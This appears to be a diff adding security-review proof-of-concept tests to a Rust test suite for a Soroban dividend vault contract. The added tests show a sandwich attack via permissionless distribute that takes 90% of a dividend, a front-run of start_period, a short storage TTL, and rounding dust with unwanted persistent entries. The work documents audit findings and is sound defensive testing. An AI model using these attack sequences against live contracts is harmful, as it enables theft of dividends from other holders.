@@ -144,3 +144,103 @@ fn rejects_bad_amounts() {
     s.vault.lock(&s.share, &a, &(10 * U));
     assert!(s.vault.try_unlock(&s.share, &a, &(11 * U)).is_err());
 }
+
+// ------------------------------------------------ security review PoC tests
+
+#[test]
+fn poc_f01_permissionless_distribute_sandwich_steals_dividend() {
+    let s = setup();
+    let loyal = s.holder(100 * U);
+    let flipper = s.holder(900 * U);
+    // Give the attacker just 1 stroop ($0.0000001) of USDC.
+    StellarAssetClient::new(&s.env, &s.usdc.address).mint(&flipper, &1);
+
+    // Loyal holder locks for the entire period 1.
+    s.vault.lock(&s.share, &loyal, &(100 * U));
+    s.vault.start_period(&s.share);
+
+    // Right before the company pays 100 USDC for period 1, the flipper locks
+    // 900 shares and calls distribute(1) to advance to period 2 immediately.
+    s.vault.lock(&s.share, &flipper, &(900 * U));
+    s.vault.distribute(&s.share, &flipper, &1);
+    assert_eq!(s.vault.pool(&s.share).period, 2);
+    assert_eq!(s.vault.pool(&s.share).active_total, 1_000 * U);
+
+    // Company distributes 100 USDC; flipper captures 90% and unlocks immediately.
+    // Loyal receives 10 USDC plus the 1-stroop Period-1 dust distribution.
+    s.vault.distribute(&s.share, &s.company, &(100 * U));
+    assert_eq!(s.vault.claim(&s.share, &flipper), 90 * U);
+    assert_eq!(s.vault.claim(&s.share, &loyal), 10 * U + 1);
+    s.vault.unlock(&s.share, &flipper, &(900 * U));
+    assert_eq!(s.share_balance(&flipper), 900 * U);
+}
+
+#[test]
+fn poc_f10_first_claimer_front_runs_start_period() {
+    let s = setup();
+    let alice = s.holder(100 * U);
+    let bob = s.holder(100 * U);
+
+    // Alice claims/locks first and immediately triggers permissionless start_period.
+    s.vault.lock(&s.share, &alice, &(100 * U));
+    assert_eq!(s.vault.start_period(&s.share), 1);
+
+    // Bob claims/locks right after; his shares are stuck pending until period 2.
+    s.vault.lock(&s.share, &bob, &(100 * U));
+
+    // Period 1 dividend goes 100% to Alice and 0% to Bob.
+    s.vault.distribute(&s.share, &s.company, &(100 * U));
+    assert_eq!(s.vault.claim(&s.share, &alice), 100 * U);
+    assert_eq!(s.vault.claim(&s.share, &bob), 0);
+}
+
+#[test]
+fn poc_f09_vault_period_start_ttl_short_and_unextended() {
+    use soroban_sdk::testutils::storage::Persistent as _;
+    let s = setup();
+    let a = s.holder(100 * U);
+    s.vault.lock(&s.share, &a, &(100 * U));
+    s.vault.start_period(&s.share);
+
+    let ttl = s.env.as_contract(&s.vault.address, || {
+        s.env
+            .storage()
+            .persistent()
+            .get_ttl(&DataKey::PeriodStart(s.share.clone(), 1))
+    });
+    // 14-day TTL is far below a 365-day dividend period (6,307,200 ledgers).
+    assert_eq!(ttl, TTL_EXTEND_TO);
+    assert!(ttl < 365 * DAY_IN_LEDGERS);
+}
+
+#[test]
+fn poc_f13_vault_rounding_dust_and_zombie_position() {
+    let s = setup();
+    let a = s.holder(100 * U);
+    let b = s.holder(100 * U);
+    let c = s.holder(100 * U);
+    let stranger = Address::generate(&s.env);
+
+    s.vault.lock(&s.share, &a, &(100 * U));
+    s.vault.lock(&s.share, &b, &(100 * U));
+    s.vault.lock(&s.share, &c, &(100 * U));
+    s.vault.start_period(&s.share);
+
+    // 100 stroops split across 3 equal holders leaves 1 stroop stranded forever.
+    s.vault.distribute(&s.share, &s.company, &100);
+    let claimed =
+        s.vault.claim(&s.share, &a) + s.vault.claim(&s.share, &b) + s.vault.claim(&s.share, &c);
+    assert_eq!(claimed, 99);
+    assert_eq!(s.usdc.balance(&s.vault.address), 1);
+
+    // Even a stranger with 0 shares writes a persistent Position entry when
+    // calling claim() because pos.debt == pool.acc != 0.
+    assert_eq!(s.vault.claim(&s.share, &stranger), 0);
+    let persisted = s.env.as_contract(&s.vault.address, || {
+        s.env
+            .storage()
+            .persistent()
+            .has(&DataKey::Position(s.share.clone(), stranger.clone()))
+    });
+    assert!(persisted);
+}
